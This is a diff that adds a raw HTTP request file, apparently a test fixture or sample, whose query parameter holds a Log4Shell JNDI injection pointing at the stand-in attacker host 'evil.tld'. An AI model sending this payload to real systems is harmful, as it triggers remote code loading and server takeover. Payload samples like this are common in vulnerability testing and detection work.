@@ -1,0 +1,4 @@
+GET /a?id="${jndi:ldaps://evil.tld:636/a}" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
